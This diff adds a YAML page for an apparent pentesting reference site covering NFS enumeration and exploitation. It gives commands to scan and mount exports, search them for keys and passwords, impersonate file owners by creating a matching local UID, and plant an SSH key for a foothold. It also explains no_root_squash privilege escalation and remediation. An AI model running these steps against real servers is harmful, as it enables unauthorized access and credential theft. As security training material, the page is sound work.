@@ -1,0 +1,187 @@
+id: nfs
+name: NFS
+button: NFS
+ports:
+  - { port: 2049, proto: tcp, default: true, note: nfs }
+  - { port: 111, proto: tcp, note: rpcbind }
+aliases: [rpcbind, portmapper, mountd, showmount, nfs-share]
+category: file
+os: [linux, unix]
+tags: [anon, download, upload, rce]
+summary: >
+  Linux file sharing that trusts the UID your machine claims. Mount the export,
+  then become any file owner except root.
+
+about: |
+  NFS (Network File System) is the Unix counterpart of SMB: it shares folders
+  that clients **mount** as if they were local. You find it on Linux servers,
+  NAS boxes and backup hosts.
+
+  The key fact: **NFSv3 has no user authentication.** The server checks *which
+  host* you are and then trusts the **UID/GID your machine claims**. Create a
+  local user with UID 1000 and the server treats you as its UID 1000. Most NFS
+  attacks follow from that: read anyone's files, plant an SSH key in a home
+  directory, or, with `no_root_squash`, become root.
+
+how_it_works: |
+  | Port | Service |
+  |---|---|
+  | **111** tcp/udp | `rpcbind`: tells clients which port each RPC service uses (not Windows RPC) |
+  | **2049** tcp/udp | `nfs` itself |
+  | random high | `mountd`, `nlockmgr`: helpers for NFSv2/3 |
+
+  | Version | What changes for you |
+  |---|---|
+  | NFSv2 / v3 | Trusts client UID/GID → **impersonation works**. Needs rpcbind and mountd |
+  | NFSv4 | Only port 2049. Can use Kerberos (`sec=krb5`), which stops UID tricks; many servers still use plain `sec=sys` |
+
+  **`ls -l` names lie.** Owner names come from *your* `/etc/passwd`. Use `ls -n`
+  and note the **numbers**: that is what you impersonate.
+
+  **root_squash** (the default) maps your root to `nobody`, so files owned by
+  root stay off-limits even though you are root locally. Every other UID works.
+
+auth_modes: [anon]
+
+steps:
+  - id: scan
+    title: Scan it
+    why: Every RPC service, the exports and a file listing with permissions.
+    tags: [scan, anon]
+    tools:
+      - tool: nmap
+        commands:
+          - cmd: "sudo nmap -sV -sC -p 111,{{port}} {{target}}{{#outdir}} -oA {{outdir}}/nfs{{/outdir}}"
+          - cmd: "sudo nmap -sV -p 111,{{port}} --script 'nfs*' {{target}}"
+            note: exports, file listing, disk stats
+      - tool: rpcinfo
+        commands:
+          - cmd: "rpcinfo -p {{target}}"
+    output: |
+      | nfs-showmount:
+      |_  /mnt/nfs 10.10.10.0/24                        ← export + who may mount it
+      | nfs-ls: Volume /mnt/nfs
+      |   access: Read Lookup NoModify NoExtend NoDelete NoExecute   ← what YOU can do
+      | PERMISSION  UID    GID    SIZE  FILENAME
+      | rw-r--r--   0      0      1872  id_rsa            ← owned by root, and readable
+    read_output:
+      - "`nfs-ls` `access:` = your rights on that export"
+      - "UID / GID columns = the numbers to impersonate"
+
+  - id: exports
+    title: List the exports
+    why: Which folders are shared, and to whom.
+    tags: [anon]
+    tools:
+      - tool: showmount
+        commands:
+          - cmd: "showmount -e {{target}}"
+    output: |
+      Export list for 10.10.10.5:
+      /mnt/nfs 10.10.10.0/24        ← any host in that subnet
+      /home    *                    ← * = any host at all
+    read_output:
+      - "`*` = anyone who can reach the server may mount it (report it)"
+      - "Empty or an error on an NFSv4-only server (no mountd): mount `/` instead, as in the next step"
+
+  - id: mount
+    title: Mount it and look around
+    why: Read it like a local folder; search for keys, backups and configs.
+    tags: [anon, download]
+    tools:
+      - tool: mount
+        commands:
+          - cmd: "mkdir -p target-NFS && sudo mount -t nfs {{target}}:/{{?export}} ./target-NFS -o nolock"
+            note: one export; add vers=3 or vers=4 if it fails
+          - cmd: "sudo mount -t nfs {{target}}:/ ./target-NFS -o nolock"
+            note: "NFSv4: every export under /"
+          - cmd: "ls -lan target-NFS && grep -riE 'pass|key|secret' target-NFS 2>/dev/null"
+            note: numeric owners, then search
+          - cmd: "sudo umount ./target-NFS"
+            note: when finished
+    tables:
+      - columns: [Option, Why]
+        rows:
+          - ["`-t nfs`", "Filesystem type"]
+          - ["`-o nolock`", "Skip NFS locking (avoids hangs)"]
+          - ["`vers=3` / `vers=4`", "Force a protocol version when the default fails"]
+    read_output:
+      - "Look for SSH keys, backups, scripts, configs and whole home directories"
+
+  - id: impersonate
+    title: "Permission denied? Become the owner's UID"
+    why: The server trusts the UID you claim. Create a local user with that UID.
+    tags: [anon, download]
+    tools:
+      - tool: bash
+        commands:
+          - cmd: "ls -n target-NFS/{{?dir}}"
+            note: note the owner's numeric UID
+          - cmd: "sudo useradd -u {{?uid}} -M nfsuser"
+            note: local user with the same UID, no home directory
+          - cmd: "sudo -u nfsuser ls -la target-NFS/{{?dir}}"
+    output: |
+      drwx------ 1001 1001 4096 Dec  2 19:57 alice      ← UID 1001
+    read_output:
+      - "Works for every UID except 0 (root_squash maps root to nobody)"
+      - "`all_squash` on the export = every UID becomes nobody; impersonation fails"
+
+  - id: write
+    title: Writable export → foothold or privesc
+    why: Plant an SSH key in a home directory, or abuse no_root_squash.
+    details: |
+      Files you create as the impersonated UID belong to that user, so SSH
+      accepts an `authorized_keys` you write. With **no_root_squash**, your root
+      stays root on the share: a SUID-root binary you create there runs as root
+      on the target (the target must mount it without `nosuid`).
+    tags: [upload]
+    tools:
+      - tool: bash
+        commands:
+          - cmd: "ssh-keygen -t ed25519 -f nfs_key -N ''"
+          - cmd: "sudo -u nfsuser mkdir -p target-NFS/{{?home}}/.ssh && sudo -u nfsuser tee -a target-NFS/{{?home}}/.ssh/authorized_keys < nfs_key.pub"
+            note: append, don't overwrite the owner's keys
+          - cmd: "sudo -u nfsuser chmod 700 target-NFS/{{?home}}/.ssh && sudo -u nfsuser chmod 600 target-NFS/{{?home}}/.ssh/authorized_keys"
+          - cmd: "ssh -i nfs_key {{?owner}}@{{target}}"
+    warnings:
+      - type: info
+        text: Note every file you add, for cleanup and the report.
+
+config_review:
+  file: /etc/exports
+  read: "cat /etc/exports; exportfs -v 2>/dev/null"
+  intro: |
+    Format: `<folder> <who>(<options>)`. Example red flags:
+    `/home *(rw,no_root_squash,insecure)`.
+  rows:
+    - setting: "rw"
+      why: Read-write; you can plant files
+    - setting: "* (or a wide subnet)"
+      why: Anyone who can reach it may mount
+    - setting: "no_root_squash"
+      why: Client root stays root on the share → SUID-root privesc
+    - setting: "insecure"
+      why: Requests from ports ≥ 1024 accepted; non-root tools can talk to NFS
+    - setting: "nohide"
+      why: Filesystems mounted inside the export are shared too
+    - setting: "all_squash"
+      why: (Safe) every client UID becomes nobody; blocks impersonation
+
+report:
+  findings:
+    - Exports available to any host (`*`)
+    - "`no_root_squash` on an export"
+    - Sensitive data (keys, backups) on exports
+    - UID-based trust (NFSv3 / sec=sys) allows user impersonation
+  remediation: |
+    Restrict exports to specific hosts, keep `root_squash`, export read-only
+    where possible, and use NFSv4 with Kerberos (`sec=krb5p`).
+
+see_also: [smb, rsync, ssh]
+sources:
+  - { title: "HackTricks: Pentesting NFS", url: "https://book.hacktricks.wiki/en/network-services-pentesting/nfs-service-pentesting.html" }
+  - { title: "exports(5) manual", url: "https://man7.org/linux/man-pages/man5/exports.5.html" }
+
+seo:
+  title: "NFS Enumeration (Port 2049): showmount, Mount, UID Tricks"
+  description: "NFS enumeration on port 111 and 2049: rpcinfo, nmap nfs scripts, showmount -e, mount exports, read files owned by other UIDs, and no_root_squash."
